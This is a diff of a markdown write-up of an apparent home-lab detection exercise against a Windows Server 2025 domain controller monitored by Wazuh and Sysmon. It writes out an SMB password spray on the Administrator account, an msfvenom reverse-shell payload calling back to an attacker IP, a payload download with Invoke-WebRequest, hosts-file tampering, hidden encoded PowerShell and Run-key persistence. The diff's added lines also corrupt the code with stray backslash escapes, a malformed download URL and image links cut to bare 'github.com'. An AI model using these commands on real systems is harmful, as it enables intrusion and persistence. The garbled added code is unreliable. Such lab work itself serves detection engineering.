@@ -28,8 +28,7 @@ netexec smb 192.168.56.10 -u '' -p '' --shares
   * **Share Enumeration Blocked (`STATUS_ACCESS_DENIED`):** Prevents unauthenticated users from listing domain shares (`SYSVOL`, `NETLOGON`).
 * **Security Observation (`Null Auth:True`):** SMB null session authentication succeeded (`[+] Company.local\:`) at the protocol level, generating an `ANONYMOUS LOGON` (`Logon Type 3`) network event.
 
-<img width="1563" height="1178" alt="image" src="https://github.com/user-attachments/assets/89331b13-6220-474b-a9ad-55d7a37feb90" />
-
+<img width="1563" height="1178" alt="image" src="https://github.com" />
 
 ---
 
@@ -38,25 +37,23 @@ netexec smb 192.168.56.10 -u '' -p '' --shares
 **Commands Executed (Kali):**
 ```bash
 printf 'Password123!\nWelcome2026!\nWinter2026!\nAdmin1234\n' > passwords.txt
-for p in $(cat passwords.txt); do smbclient -L //192.168.56.10 -U "Company.local\\Administrator%$p"; done
+for p in \$(cat passwords.txt); do smbclient -L //192.168.56.10 -U "Company.local\\Administrator%\$p"; done
 ```
 
 **Troubleshooting & Protocol Note:**
 * Initial spray attempts with `netexec` and `hydra` (`smb://`) encountered timeouts/protocol errors due to **Windows Server 2025's** hardened SMBv3 + NTLMv2 enforcement.
 * Pivoted to `smbclient`, which natively negotiates SMBv3 + NTLMv2, executing 4 controlled login attempts (`NT_STATUS_LOGON_FAILURE`) without triggering the domain account lockout threshold.
 
-<img width="1590" height="346" alt="image" src="https://github.com/user-attachments/assets/4defb453-6a8a-4a0f-92e0-4dca819f1298" />
-
+<img width="1590" height="346" alt="image" src="https://github.com" />
 
 **Wazuh SIEM Detection Verified:**
 * **Wazuh Rule `60122` (Level 5):** *Logon Failure - Unknown user or bad password* (4 consecutive alerts logged, capturing Windows **Event ID 4625**, `Logon Type 3`, and attacker IP `192.168.56.101`).
 
-<img width="1699" height="728" alt="image" src="https://github.com/user-attachments/assets/21cb0868-3bdb-405a-96b6-b0f1f4bee58d" />
-
+<img width="1699" height="728" alt="image" src="https://github.com" />
 
 ---
 
-## 📂 Phase 3: Payload Drop & File Integrity Monitoring (MITRE T1105 / T1565)
+## 📂 Phase 3: Payload Drop, FIM Tampering, Encoded Execution & Persistence (MITRE T1105 / T1565 / T1059.001 / T1547.001)
 
 **Commands Executed:**
 ```bash
@@ -65,13 +62,15 @@ msfvenom -p windows/x64/shell_reverse_tcp LHOST=192.168.56.101 LPORT=4444 -f exe
 python3 -m http.server 8000
 ```
 ```powershell
-# Win-DC01: Pull payload & tamper with hosts file
-$ip = "192.168.56.101"
-$port = "8000"
-$file = "update_patch.exe"
-Invoke-WebRequest -Uri "http://${ip}:${port}/${file}" -OutFile "C:\Users\Public\${file}" -UseBasicParsing
+# Win-DC01: Payload drop, hosts tampering, encoded PowerShell & Run persistence
+\$ip = "192.168.56.101"
+\$port = "8000"
+\$file = "update_patch.exe"
+Invoke-WebRequest -Uri "http://\${ip}:port/{file}" -OutFile "C:\Users\Public\${file}" -UseBasicParsing
 Copy-Item C:\Windows\System32\whoami.exe C:\Users\Public\test_drop.exe
 Add-Content -Path "C:\Windows\System32\drivers\etc\hosts" -Value "`n192.168.56.101 internal-portal.company.local"
+powershell.exe -NoP -NonI -W Hidden -Enc dwBoAG8AYQBtAGkA
+reg add "HKCU\Software\Microsoft\Windows\CurrentVersion\Run" /v "UpdaterService" /t REG_SZ /d "C:\Users\Public\test_drop.exe" /f
 ```
 
 **Wazuh SIEM & Endpoint Detection Verified:**
@@ -79,30 +78,15 @@ Add-Content -Path "C:\Windows\System32\drivers\etc\hosts" -Value "`n192.168.56.1
 * **Wazuh Rule `92207` (Level 12):** *Executable file dropped in Users\Public folder* (`Sysmon Event ID 11`).
 * **Wazuh Rule `92213` (Level 15):** *Executable file dropped in folder commonly used by malware* (Critical-severity Sysmon detection).
 * **Wazuh Rule `550` (Level 7):** *Integrity checksum changed* (Real-time FIM `syscheck` alert triggered by modifying `C:\Windows\System32\drivers\etc\hosts`).
+* **Encoded PowerShell & Registry Persistence:** Executed Base64-encoded `whoami` (`Sysmon Event ID 1`) and verified `HKCU\...\Run` modification telemetry before restoring all modified files and registry keys during post-test cleanup.
 * **Tuning Observation:** Identified `Rule 61640` (*Sysmon - Suspicious Process - explorer.exe*, Level 12) firing on benign Explorer activity—flagged as a candidate for allowlist tuning.
 
-<img width="3397" height="1156" alt="image" src="https://github.com/user-attachments/assets/69ef5c28-9bc9-42f8-ad65-854f07d5ca1e" />
-
-
----
-
-## ⚙️ Phase 4: Encoded PowerShell Execution & Registry Persistence (MITRE T1059.001 / T1547.001)
-
-**Commands Executed (`Win-DC01`):**
-```powershell
-powershell.exe -NoP -NonI -W Hidden -Enc dwBoAG8AYQBtAGkA
-reg add "HKCU\Software\Microsoft\Windows\CurrentVersion\Run" /v "UpdaterService" /t REG_SZ /d "C:\Users\Public\test_drop.exe" /f
-```
-
-**Wazuh SIEM Detection Verified:**
-* **Wazuh Rule `92066` (Level 4):** *`whoami.exe` binary in a suspicious location launched by `powershell.exe`* (`Sysmon Event ID 1` process creation tracking parent-child execution from Base64-encoded PowerShell).
-* **Registry Persistence Monitoring:** Verified `HKCU\...\Run` modification telemetry and restored all modified files/registry keys during post-test cleanup.
-
-<img width="3427" height="1143" alt="04 - Rule ID 92066_Rule ID 92213" src="https://github.com/user-attachments/assets/09edfde7-d01e-43aa-ad2b-410f568410d3" />
+<img width="3397" height="1156" alt="image" src="https://github.com" />
 
 ---
 
 ## 📝 Key Lessons Learned
 1. **Defense-in-Depth Validation:** Testing against Windows Server 2025 demonstrated how enforced SMBv3/NTLMv2 signing blocks legacy attack tools, while Windows Defender + Sysmon + Wazuh FIM provide layered prevention and detection.
-2. **High-Fidelity Sysmon Detections:** Sysmon Event IDs `1` and `11` mapped directly to high-severity Wazuh rules (`92207`, `92213`, `92066`), catching payload drops in `C:\Users\Public\` and encoded PowerShell child processes immediately.
+2. **High-Fidelity Detections Across Telemetry Sources:** Sysmon Event IDs `1` and `11` alongside real-time FIM (`syscheck`) mapped directly to high-signal Wazuh rules (`92207`, `92213`, `550`), catching payload drops in `C:\Users\Public\` and `hosts` file tampering immediately.
 3. **Ongoing False-Positive Tuning:** Observing benign triggers like `Rule 61640` (`explorer.exe`) reinforced that SIEM tuning is continuous—even after initial baseline filtering.
+
